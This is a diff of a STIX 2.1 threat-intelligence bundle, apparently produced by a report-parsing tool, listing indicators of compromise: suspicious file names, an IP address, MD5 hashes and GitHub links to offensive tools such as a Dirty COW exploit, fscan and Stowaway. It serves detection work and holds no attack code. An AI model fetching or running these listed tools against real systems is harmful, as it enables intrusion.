             "description": "**Indicator: iox.rar** `based-on` **iox.rar**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--0e91204c-20dc-5afa-a080-2d014fe55662",
@@ -3047,11 +2931,11 @@
             "spec_version": "2.1",
             "id": "indicator--7ab1c507-04c5-5027-95f7-d1a0a3ae58ac",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.063078Z",
+            "created": "2026-12-25T01:53:26.833986Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.063078Z",
+            "modified": "2026-12-25T01:53:26.833986Z",
             "name": "Indicator: Rar.exe",
             "x_ctiparsor_mentions": [
                 {
@@ -3077,13 +2961,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--61e058ef-6e05-4419-ac06-a79b7ee49a68",
+            "id": "relationship--fabe9e4a-3317-4aa7-9c8d-2405ccc8c592",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.063334Z",
+            "created": "2026-12-25T01:53:26.834235Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.063334Z",
+            "modified": "2026-12-25T01:53:26.834235Z",
             "relationship_type": "based-on",
             "description": "**Indicator: Rar.exe** `based-on` **Rar.exe**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--7ab1c507-04c5-5027-95f7-d1a0a3ae58ac",
@@ -3096,11 +2980,11 @@
             "spec_version": "2.1",
             "id": "indicator--82b791f9-4553-5cc7-9a96-344af0f00cca",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.063546Z",
+            "created": "2026-12-25T01:53:26.8344Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.063546Z",
+            "modified": "2026-12-25T01:53:26.8344Z",
             "name": "Indicator: agent.zip",
             "x_ctiparsor_mentions": [
                 {
@@ -3126,13 +3010,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--cc23341d-981f-427c-a3c7-2e8c61b6d3f1",
+            "id": "relationship--14f1fd5e-ed67-4522-a1c2-c7a8d7203baf",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.063872Z",
+            "created": "2026-12-25T01:53:26.834636Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.063872Z",
+            "modified": "2026-12-25T01:53:26.834636Z",
             "relationship_type": "based-on",
             "description": "**Indicator: agent.zip** `based-on` **agent.zip**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--82b791f9-4553-5cc7-9a96-344af0f00cca",
@@ -3145,11 +3029,11 @@
             "spec_version": "2.1",
             "id": "indicator--8c2b52cc-0a23-505e-af59-7b07eff60905",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.064028Z",
+            "created": "2026-12-25T01:53:26.834786Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.064028Z",
+            "modified": "2026-12-25T01:53:26.834786Z",
             "name": "Indicator: agentu.exe",
             "x_ctiparsor_mentions": [
                 {
@@ -3175,13 +3059,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--9aaf9445-45c1-4951-8d03-3adb3deaa7bf",
+            "id": "relationship--fa0f8767-7283-4b7f-9cc1-114609259921",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.064244Z",
+            "created": "2026-12-25T01:53:26.835012Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.064244Z",
+            "modified": "2026-12-25T01:53:26.835012Z",
             "relationship_type": "based-on",
             "description": "**Indicator: agentu.exe** `based-on` **agentu.exe**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--8c2b52cc-0a23-505e-af59-7b07eff60905",
@@ -3194,11 +3078,11 @@
             "spec_version": "2.1",
             "id": "indicator--a606b18f-429e-5597-aeae-581cad91862b",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.064387Z",
+            "created": "2026-12-25T01:53:26.835154Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.064387Z",
+            "modified": "2026-12-25T01:53:26.835154Z",
             "name": "Indicator: t.py",
             "x_ctiparsor_mentions": [
                 {
@@ -3224,13 +3108,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--8e99c4aa-9697-41a5-af37-2e0c3a679ebe",
+            "id": "relationship--ce349178-0284-4eb9-8d15-7fdee41ed520",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.064634Z",
+            "created": "2026-12-25T01:53:26.835418Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.064634Z",
+            "modified": "2026-12-25T01:53:26.835418Z",
             "relationship_type": "based-on",
             "description": "**Indicator: t.py** `based-on` **t.py**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--a606b18f-429e-5597-aeae-581cad91862b",
@@ -3243,11 +3127,11 @@
             "spec_version": "2.1",
             "id": "indicator--510bdd5b-3174-5ae6-bd0f-dc6cea12b8fe",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.064787Z",
+            "created": "2026-12-25T01:53:26.835575Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.064787Z",
+            "modified": "2026-12-25T01:53:26.835575Z",
             "name": "Indicator: t1.sh",
             "x_ctiparsor_mentions": [
                 {
@@ -3273,13 +3157,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--1754dbfd-a84f-452c-a768-f97c74d8a630",
+            "id": "relationship--c38cbdf8-03ec-4af5-b06e-705193349fba",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.065022Z",
+            "created": "2026-12-25T01:53:26.835805Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.065022Z",
+            "modified": "2026-12-25T01:53:26.835805Z",
             "relationship_type": "based-on",
             "description": "**Indicator: t1.sh** `based-on` **t1.sh**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--510bdd5b-3174-5ae6-bd0f-dc6cea12b8fe",
@@ -3292,11 +3176,11 @@
             "spec_version": "2.1",
             "id": "indicator--3a81f19e-eb1f-5656-991e-d08700833909",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.06517Z",
+            "created": "2026-12-25T01:53:26.835952Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.06517Z",
+            "modified": "2026-12-25T01:53:26.835952Z",
             "name": "Indicator: c.bat",
             "x_ctiparsor_mentions": [
                 {
@@ -3322,13 +3206,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--b60601c5-4960-4424-b454-46c58bd716a6",
+            "id": "relationship--a0b860a0-3cb0-40a0-bd78-b047cbb01f6a",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.065378Z",
+            "created": "2026-12-25T01:53:26.836172Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.065378Z",
+            "modified": "2026-12-25T01:53:26.836172Z",
             "relationship_type": "based-on",
             "description": "**Indicator: c.bat** `based-on` **c.bat**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--3a81f19e-eb1f-5656-991e-d08700833909",
@@ -3341,11 +3225,11 @@
             "spec_version": "2.1",
             "id": "indicator--38232e35-2752-5e98-9376-01cc63fc3d72",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.065552Z",
+            "created": "2026-12-25T01:53:26.836483Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.065552Z",
+            "modified": "2026-12-25T01:53:26.836483Z",
             "name": "Indicator: 45.17.43.250",
             "indicator_types": [
                 "malicious-activity"
@@ -3380,13 +3264,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--7255464e-60c8-4183-9dd8-239260591407",
+            "id": "relationship--b62e43eb-9359-417b-a56c-02de564ed5d0",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.06581Z",
+            "created": "2026-12-25T01:53:26.836959Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.06581Z",
+            "modified": "2026-12-25T01:53:26.836959Z",
             "relationship_type": "based-on",
             "description": "**Indicator: 45.17.43.250** `based-on` **45.17.43.250**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--38232e35-2752-5e98-9376-01cc63fc3d72",
@@ -3399,11 +3283,11 @@
             "spec_version": "2.1",
             "id": "indicator--2ec9b4d1-6e0e-5f8a-9666-dfc07c22377f",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.065966Z",
+            "created": "2026-12-25T01:53:26.837166Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.065966Z",
+            "modified": "2026-12-25T01:53:26.837166Z",
             "name": "Indicator: feda15d3509b210cb05eacc22485a78c",
             "indicator_types": [
                 "malicious-activity"
@@ -3429,13 +3313,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--808d6f87-4cfb-4435-8998-ad042ab72bea",
+            "id": "relationship--b1c15daf-be44-44e2-a279-3ac6bb0363ff",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.06625Z",
+            "created": "2026-12-25T01:53:26.837515Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.06625Z",
+            "modified": "2026-12-25T01:53:26.837515Z",
             "relationship_type": "based-on",
             "description": "**Indicator: feda15d3509b210cb05eacc22485a78c** `based-on` **feda15d3509b210cb05eacc22485a78c**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--2ec9b4d1-6e0e-5f8a-9666-dfc07c22377f",
@@ -3448,11 +3332,11 @@
             "spec_version": "2.1",
             "id": "indicator--55c244de-3ecd-5e51-9afe-cf7c020d811a",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.066401Z",
+            "created": "2026-12-25T01:53:26.837794Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.066401Z",
+            "modified": "2026-12-25T01:53:26.837794Z",
             "name": "Indicator: c9f4c41c195b25675bfa860eb9b45945",
             "indicator_types": [
                 "malicious-activity"
@@ -3478,13 +3362,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--5aba5ae0-9d09-454e-a226-2bea039b4e0a",
+            "id": "relationship--eb781414-0a1f-4e23-9208-d60a6a41bb37",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.066731Z",
+            "created": "2026-12-25T01:53:26.838208Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.066731Z",
+            "modified": "2026-12-25T01:53:26.838208Z",
             "relationship_type": "based-on",
             "description": "**Indicator: c9f4c41c195b25675bfa860eb9b45945** `based-on` **c9f4c41c195b25675bfa860eb9b45945**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--55c244de-3ecd-5e51-9afe-cf7c020d811a",
@@ -3497,11 +3381,11 @@
             "spec_version": "2.1",
             "id": "indicator--9364a076-8657-5771-8a9c-f99c101dcb13",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.066879Z",
+            "created": "2026-12-25T01:53:26.83841Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.066879Z",
+            "modified": "2026-12-25T01:53:26.83841Z",
             "name": "Indicator: b7b3647e06f23b9e83d0b1cce3e71642",
             "indicator_types": [
                 "malicious-activity"
@@ -3527,13 +3411,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--c79ccc29-ab64-4cb9-9a28-892b20ddaba8",
+            "id": "relationship--38cc0c68-dba1-4341-ae02-71546aca1b09",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.067175Z",
+            "created": "2026-12-25T01:53:26.838727Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.067175Z",
+            "modified": "2026-12-25T01:53:26.838727Z",
             "relationship_type": "based-on",
             "description": "**Indicator: b7b3647e06f23b9e83d0b1cce3e71642** `based-on` **b7b3647e06f23b9e83d0b1cce3e71642**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--9364a076-8657-5771-8a9c-f99c101dcb13",
@@ -3546,11 +3430,11 @@
             "spec_version": "2.1",
             "id": "indicator--e1890abc-5796-5490-8a2e-1097aeec9d51",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.067347Z",
+            "created": "2026-12-25T01:53:26.838892Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.067347Z",
+            "modified": "2026-12-25T01:53:26.838892Z",
             "name": "Indicator: 64e3a3458b3286caaac821c343d4b208",
             "indicator_types": [
                 "malicious-activity"
@@ -3576,13 +3460,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--2db2749d-6069-4f18-bf7c-8fc2bc087e39",
+            "id": "relationship--a0fb3072-8a77-4014-a37e-10469a11772a",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.067736Z",
+            "created": "2026-12-25T01:53:26.839186Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.067736Z",
+            "modified": "2026-12-25T01:53:26.839186Z",
             "relationship_type": "based-on",
             "description": "**Indicator: 64e3a3458b3286caaac821c343d4b208** `based-on` **64e3a3458b3286caaac821c343d4b208**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--e1890abc-5796-5490-8a2e-1097aeec9d51",
@@ -3595,11 +3479,11 @@
             "spec_version": "2.1",
             "id": "indicator--7fe97561-efe8-56fe-8751-c184db92be21",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.067966Z",
+            "created": "2026-12-25T01:53:26.839348Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.067966Z",
+            "modified": "2026-12-25T01:53:26.839348Z",
             "name": "Indicator: 20b70dac937377b6d0699a44721acd80",
             "indicator_types": [
                 "malicious-activity"
@@ -3625,13 +3509,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--27d2b210-65a4-4483-b6d3-e141b11c838a",
+            "id": "relationship--40c99ae7-0d80-4399-ace5-a5dff8f71141",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.068317Z",
+            "created": "2026-12-25T01:53:26.839641Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.068317Z",
+            "modified": "2026-12-25T01:53:26.839641Z",
             "relationship_type": "based-on",
             "description": "**Indicator: 20b70dac937377b6d0699a44721acd80** `based-on` **20b70dac937377b6d0699a44721acd80**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--7fe97561-efe8-56fe-8751-c184db92be21",
@@ -3644,11 +3528,11 @@
             "spec_version": "2.1",
             "id": "indicator--8959818e-a2fc-5eb4-a81c-cd5d9fde01b1",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.068489Z",
+            "created": "2026-12-25T01:53:26.839815Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.068489Z",
+            "modified": "2026-12-25T01:53:26.839815Z",
             "name": "Indicator: de778443619f37e2224898a9a800fa78",
             "indicator_types": [
                 "malicious-activity"
@@ -3674,13 +3558,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--b6544eb4-4de8-4017-b58f-b164fb22cf97",
+            "id": "relationship--dbd418a5-d03c-4ff3-8156-0433f4dcab69",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.068765Z",
+            "created": "2026-12-25T01:53:26.840107Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.068765Z",
+            "modified": "2026-12-25T01:53:26.840107Z",
             "relationship_type": "based-on",
             "description": "**Indicator: de778443619f37e2224898a9a800fa78** `based-on` **de778443619f37e2224898a9a800fa78**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--8959818e-a2fc-5eb4-a81c-cd5d9fde01b1",
@@ -3693,11 +3577,11 @@
             "spec_version": "2.1",
             "id": "indicator--6a70cdf6-dfc9-551e-a1a2-91118107664b",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.068972Z",
+            "created": "2026-12-25T01:53:26.840436Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.068972Z",
+            "modified": "2026-12-25T01:53:26.840436Z",
             "name": "Indicator: https://github.com/geotools/geotools/security/advisories/GHSA-w3pj-wh35-fq8w",
             "indicator_types": [
                 "malicious-activity"
@@ -3723,13 +3607,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--a7020337-0260-4a99-b056-412bfb7dfeae",
+            "id": "relationship--91e3aef2-04d7-4cda-9bfa-b968b30b1430",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.069353Z",
+            "created": "2026-12-25T01:53:26.840945Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.069353Z",
+            "modified": "2026-12-25T01:53:26.840945Z",
             "relationship_type": "based-on",
             "description": "**Indicator: hxxps://github.com/geotools/geotools/security/advisories/GHSA-w3pj-wh35-fq8w** `based-on` **hxxps://github.com/geotools/geotools/security/advisories/GHSA-w3pj-wh35-fq8w**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--6a70cdf6-dfc9-551e-a1a2-91118107664b",
@@ -3742,11 +3626,11 @@
             "spec_version": "2.1",
             "id": "indicator--39038b7e-387c-5c3d-a182-f8197330ef9a",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.069539Z",
+            "created": "2026-12-25T01:53:26.841154Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.069539Z",
+            "modified": "2026-12-25T01:53:26.841154Z",
             "name": "Indicator: https://github.com/firefart/dirtycow",
             "indicator_types": [
                 "malicious-activity"
@@ -3772,13 +3656,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--f3cc9ca4-8d49-44eb-a10e-a45d551bbba0",
+            "id": "relationship--2ab87423-221f-4f18-bb96-27b9f8241c9f",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.069972Z",
+            "created": "2026-12-25T01:53:26.841435Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.069972Z",
+            "modified": "2026-12-25T01:53:26.841435Z",
             "relationship_type": "based-on",
             "description": "**Indicator: hxxps://github.com/firefart/dirtycow** `based-on` **hxxps://github.com/firefart/dirtycow**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--39038b7e-387c-5c3d-a182-f8197330ef9a",
@@ -3791,11 +3675,11 @@
             "spec_version": "2.1",
             "id": "indicator--22ccbc46-6e55-597d-9991-40c242c1b66e",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.070153Z",
+            "created": "2026-12-25T01:53:26.841655Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.070153Z",
+            "modified": "2026-12-25T01:53:26.841655Z",
             "name": "Indicator: https://github.com/T4y1oR/RingQ",
             "indicator_types": [
                 "malicious-activity"
@@ -3821,13 +3705,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--270c5959-6625-478d-91c6-62c8d45a59c2",
+            "id": "relationship--6e0bd279-91ec-4bba-a12d-963dc37b69d6",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.070505Z",
+            "created": "2026-12-25T01:53:26.842Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.070505Z",
+            "modified": "2026-12-25T01:53:26.842Z",
             "relationship_type": "based-on",
             "description": "**Indicator: hxxps://github.com/T4y1oR/RingQ** `based-on` **hxxps://github.com/T4y1oR/RingQ**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--22ccbc46-6e55-597d-9991-40c242c1b66e",
@@ -3840,11 +3724,11 @@
             "spec_version": "2.1",
             "id": "indicator--28f2a12d-5f4c-5a83-8cae-f3ff2b5befd3",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.070699Z",
+            "created": "2026-12-25T01:53:26.842213Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.070699Z",
+            "modified": "2026-12-25T01:53:26.842213Z",
             "name": "Indicator: https://github.com/shadow1ng/fscan",
             "indicator_types": [
                 "malicious-activity"
@@ -3870,13 +3754,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--e2d1e8ab-552e-48fc-b03c-832fdb95a5fa",
+            "id": "relationship--238f7612-ee0c-4d51-a8c3-611f4db19d70",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.070937Z",
+            "created": "2026-12-25T01:53:26.842461Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.070937Z",
+            "modified": "2026-12-25T01:53:26.842461Z",
             "relationship_type": "based-on",
             "description": "**Indicator: hxxps://github.com/shadow1ng/fscan** `based-on` **hxxps://github.com/shadow1ng/fscan**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--28f2a12d-5f4c-5a83-8cae-f3ff2b5befd3",
@@ -3889,11 +3773,11 @@
             "spec_version": "2.1",
             "id": "indicator--2f072a79-f949-5083-95ee-420e529b37e6",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.071113Z",
+            "created": "2026-12-25T01:53:26.842649Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.071113Z",
+            "modified": "2026-12-25T01:53:26.842649Z",
             "name": "Indicator: https://github.com/ph4ntonn/Stowaway",
             "indicator_types": [
                 "malicious-activity"
@@ -3919,13 +3803,13 @@
         {
             "type": "relationship",
             "spec_version": "2.1",
-            "id": "relationship--3e3af793-e26a-4ba1-b513-0b035b536d4c",
+            "id": "relationship--6a6b42c2-8fec-48ad-b311-c8aadaf8af36",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.07134Z",
+            "created": "2026-12-25T01:53:26.842889Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.07134Z",
+            "modified": "2026-12-25T01:53:26.842889Z",
             "relationship_type": "based-on",
             "description": "**Indicator: hxxps://github.com/ph4ntonn/Stowaway** `based-on` **hxxps://github.com/ph4ntonn/Stowaway**\n\n**Why:** The indicator's pattern is built from this observable, which the report lists.\n\n**Evidence:** observed \u00b7 **Confidence:** 90/100",
             "source_ref": "indicator--2f072a79-f949-5083-95ee-420e529b37e6",
@@ -3949,15 +3833,15 @@
         {
             "type": "report",
             "spec_version": "2.1",
-            "id": "report--c3a273e2-cea4-4a8c-8a1c-369e8f4a4463",
+            "id": "report--dcc0e080-7a90-448d-8e62-771fa752fa4c",
             "created_by_ref": "identity--df314057-d669-5e4d-aa9c-5257582a7ecd",
-            "created": "2026-12-23T13:26:04.046176Z",
+            "created": "2026-12-25T01:53:26.818061Z",
             "object_marking_refs": [
                 "marking-definition--f88d31f6-486f-44da-b317-01333bde0b82"
             ],
-            "modified": "2026-12-23T13:26:04.046176Z",
+            "modified": "2026-12-25T01:53:26.818061Z",
             "name": "sample-report",
